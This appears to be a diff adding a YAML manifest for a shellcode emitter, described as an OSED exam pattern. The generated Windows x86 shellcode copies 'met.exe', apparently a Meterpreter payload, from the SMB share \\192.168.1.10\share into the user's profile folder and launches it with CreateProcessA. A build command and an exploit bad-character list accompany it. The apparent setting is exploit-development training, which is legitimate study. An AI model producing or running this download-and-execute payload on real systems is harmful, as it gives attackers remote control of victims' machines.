@@ -1,0 +1,10 @@
+# CopyFileExA + CreateProcessA with dynamic user path (OSED exam pattern)
+# GetUserNameA -> build C:\Users\<user>\met.exe -> CopyFileExA -> CreateProcessA
+#
+# Build:
+#   uv run emitrion emitrion/manifests/win-x86/copy_userprofile_exec.yaml \
+#       --src "\\\\192.168.1.10\\share\\met.exe" \
+#       --path-suffix "\\met.exe" \
+#       --no-assemble --out emitter_out/
+template: ir_copy_userprofile_exec
+badchars: ["00", "0A", "0D"]
